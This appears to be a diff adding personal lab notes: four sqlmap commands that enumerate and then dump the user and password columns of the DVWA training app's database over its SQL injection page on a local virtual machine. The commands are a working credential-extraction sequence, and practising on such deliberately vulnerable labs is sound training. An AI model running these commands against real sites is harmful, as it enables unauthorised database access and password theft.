@@ -1,0 +1,42 @@
+to find databases 
+-----------------
+
+                                                                                                          
+┌──(thanos㉿vbox)-[~/Desktop]
+└─$ sqlmap -u "http://10.0.2.4/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \
+--cookie="PHPSESSID=3b20deb36bad791ba2349a6cd7e077d7; security=low" \
+--dbs
+
+
+
+to find tables in a database
+-----------------------------
+                                                                                                   
+┌──(thanos㉿vbox)-[~/Desktop]
+└─$ sqlmap -u "http://10.0.2.4/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \
+--cookie="PHPSESSID=3b20deb36bad791ba2349a6cd7e077d7; security=low" \
+-D dvwa --tables --batch
+        
+        
+        
+        
+ to find columns in table
+ -------------------------
+                          
+┌──(thanos㉿vbox)-[~/Desktop]
+└─$ sqlmap -u "http://10.0.2.4/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \
+--cookie="PHPSESSID=3b20deb36bad791ba2349a6cd7e077d7; security=low" \
+-D dvwa -T users --columns --batch
+
+
+
+
+to dump columns in users table
+-------------------------------
+                                                                                                          
+┌──(thanos㉿vbox)-[~/Desktop]
+└─$ sqlmap -u "http://10.0.2.4/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \
+--cookie="PHPSESSID=3b20deb36bad791ba2349a6cd7e077d7; security=low" \
+-D dvwa -T users -C user,password --dump --batch
+       
+
